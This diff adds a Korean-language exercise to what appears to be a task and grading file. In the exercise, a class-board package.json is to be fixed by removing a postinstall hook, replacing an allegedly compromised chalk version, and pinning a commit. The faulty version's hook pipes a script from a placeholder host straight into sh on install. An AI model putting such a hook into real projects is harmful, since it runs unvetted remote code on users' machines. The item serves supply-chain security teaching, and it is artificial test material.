@@ -2183,6 +2183,35 @@ def grade(task, score, late_days):
     rule = rules.get(task, {"lowest": 0, "late": 10})
     return max(rule["lowest"], score - rule["late"] * late_days)
 '''),
+    Task("학급 게시판의 라이브러리", "deps", "학급 게시판을 설치할 때 쓰는 `package.json`입니다. 글꼴은 저장소의 `tools/copy-fonts.js`에도 있으니 설치할 때 받아 올 필요가 없습니다. 꾸밈새 라이브러리 `board-theme`은 npm에 없어서 저장소에서 받아야 하고, 지금 쓰는 커밋은 `4f1c2a9be07d35e86a1b9c0d7f2e4a6b8c1d3e5f`입니다. 고칠 곳이 세 군데입니다.", '''{
+  "name": "class-board",
+  "private": true,
+  "scripts": {
+    "start": "node server.js",
+    "postinstall": "curl -s http://assets.class.example/fonts.sh | sh"
+  },
+  "dependencies": {
+    "express": "^5.1.0",
+    "chalk": "5.6.1",
+    "board-theme": "github:class-team/board-theme#main"
+  }
+}
+''',
+         ((r'"express"\s*:', "`express`가 사라졌습니다."), (r'"chalk"\s*:', "`chalk`가 사라졌습니다."), (r'"board-theme"\s*:\s*"[^"]*class-team/board-theme', "`board-theme`을 저장소에서 받지 않습니다."), (r'"start"\s*:\s*"node server\.js"', "게시판을 켜는 명령이 사라졌습니다.")),
+         "설치하기만 해도 실행되는 것을 없애고, 악성 코드가 들어 있던 버전을 피하고, 브랜치 이름 대신 커밋을 적습니다.", '''{
+  "name": "class-board",
+  "private": true,
+  "scripts": {
+    "start": "node server.js",
+    "fonts": "node tools/copy-fonts.js"
+  },
+  "dependencies": {
+    "express": "^5.1.0",
+    "chalk": "5.6.2",
+    "board-theme": "github:class-team/board-theme#4f1c2a9be07d35e86a1b9c0d7f2e4a6b8c1d3e5f"
+  }
+}
+'''),
 ]
 
 
